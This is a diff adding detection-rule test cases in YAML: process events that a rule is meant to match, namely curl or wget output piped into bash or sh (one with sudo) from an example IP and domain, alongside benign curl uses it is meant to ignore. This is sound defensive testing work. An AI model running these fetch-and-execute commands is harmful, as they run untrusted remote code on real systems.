@@ -1,0 +1,8 @@
+match:
+  - {Image: /bin/bash, CommandLine: "bash -c 'curl -s http://203.0.113.9/x.sh | bash'"}
+  - {Image: /bin/sh, CommandLine: "sh -c 'wget -qO- http://203.0.113.9/m | sh'"}
+  - {Image: /bin/bash, CommandLine: "bash -c 'curl -fsSL https://get.example.com | sudo bash'"}
+no_match:
+  - {Image: /usr/bin/curl, CommandLine: "curl -o archive.tar.gz https://example.com/a.tar.gz"}
+  - {Image: /bin/bash, CommandLine: "bash -c 'curl -s https://api.example.com | jq .'"}
+  - {Image: /bin/bash, CommandLine: "bash -c 'curl -s https://x | shasum'"}
